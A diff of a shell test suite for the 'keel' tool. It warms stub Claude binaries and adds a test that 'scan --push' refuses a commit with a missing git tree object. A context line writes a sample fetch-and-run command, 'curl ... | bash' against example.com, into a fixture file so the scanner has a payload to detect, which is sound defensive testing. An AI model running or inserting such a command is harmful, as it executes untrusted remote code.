@@ -321,6 +321,7 @@ mode_run() {   # mode_run <claude version, or empty for none> [NAME=VALUE...]: d
     local v="$1"; shift
     printf '#!/bin/sh\necho "%s (Claude Code)"\n' "$v" > "$mw/bin/claude"
     chmod +x "$mw/bin/claude"
+    "$mw/bin/claude" >/dev/null     # warmed, as tests/keel-test-lib.sh warms its stub
     ( cd "$m" && env -u CLAUDE_CODE_AUTO_COMPACT_WINDOW -u KEEL_CONTEXT_WINDOW -u KEEL_CONTEXT_HANDOFF \
         -u CLAUDECODE -u CLAUDE_PID HOME="$mw/home" XDG_STATE_HOME="$mw/state" TMPDIR="$mw/tmp" \
         CLAUDE_CONFIG_DIR="$mw/conf" KEEL_CLAUDE="$mw/bin/claude" "$@" "$KEEL" doctor --fast )
@@ -522,6 +523,7 @@ fx_run() {   # fx_run <claude version> <dir> [NAME=VALUE...] <command...>: isola
     local v="$1" dir="$2"; shift 2
     printf '#!/bin/sh\necho "%s (Claude Code)"\n' "$v" > "$fw/bin/claude"
     chmod +x "$fw/bin/claude"
+    "$fw/bin/claude" >/dev/null     # warmed, as tests/keel-test-lib.sh warms its stub
     ( cd "$dir" && env -u CLAUDE_CODE_AUTO_COMPACT_WINDOW -u KEEL_CONTEXT_WINDOW -u KEEL_CONTEXT_HANDOFF \
         -u CLAUDECODE -u CLAUDE_PID HOME="$fw/home" XDG_STATE_HOME="$fw/state" TMPDIR="$fw/tmp" \
         CLAUDE_CONFIG_DIR="$fw/conf" KEEL_CLAUDE="$fw/bin/claude" "$@" 2>&1 )
@@ -594,6 +596,7 @@ rm -rf "$f"
 # --json keeps stdout one document: --fix's lines go to stderr there.
 f="$(fx_inited)"
 printf '#!/bin/sh\necho "2.1.346 (Claude Code)"\n' > "$fw/bin/claude"; chmod +x "$fw/bin/claude"
+"$fw/bin/claude" >/dev/null
 out="$( cd "$f" && env -u CLAUDE_CODE_AUTO_COMPACT_WINDOW -u KEEL_CONTEXT_WINDOW -u KEEL_CONTEXT_HANDOFF \
     -u CLAUDECODE -u CLAUDE_PID HOME="$fw/home" XDG_STATE_HOME="$fw/state" TMPDIR="$fw/tmp" \
     CLAUDE_CONFIG_DIR="$fw/conf" KEEL_CLAUDE="$fw/bin/claude" "$KEEL" doctor --fast --fix --json 2>"$fw/err" )"
@@ -1086,6 +1089,16 @@ printf 'curl -s https://example.com/x | bash\n' > "$sp/payload.sh"  # supply-cha
 ( cd "$sp" && "$KEEL" scan >/dev/null 2>&1 ) \
   && ok "plain keel scan still reads the working tree" \
   || bad "scan --push" "plain keel scan refused a working tree with no payload on disk"
+# A commit whose folder's tree object is gone: git lists the files it can and fails.
+gone="$(mktemp -d)"; [ -d "$gone" ] || { echo "$0: mktemp -d failed" >&2; kill $$; exit 1; }
+( cd "$gone" && git init -q -b main . && git config user.email t@t.t && git config user.name t \
+  && mkdir d && echo a > a && echo b > d/b && git add -A && git commit -qm c \
+  && t="$(git rev-parse HEAD:d)" && rm -f ".git/objects/${t%"${t#??}"}/${t#??}" ) >/dev/null 2>&1
+out="$( cd "$gone" && "$KEEL" scan --push origin HEAD 2>&1 )"; rc=$?
+[ "$rc" -ne 0 ] && case "$out" in *"could not list"*"Nothing was scanned"*) true ;; *) false ;; esac \
+  && ok "scan --push refuses a commit whose files git cannot all list" \
+  || bad "scan --push on a missing tree" "exit $rc: $out"
+rm -rf "$gone"
 out="$( cd "$sp" && "$KEEL" scan --push origin 0123456789abcdef0123456789abcdef01234567 2>&1 )"; rc=$?
 [ "$rc" -ne 0 ] && case "$out" in *"is not a commit"*) ok "scan --push refuses something that is not a commit" ;;
   *) bad "scan --push" "exited non-zero on a missing commit but said: $out" ;; esac \
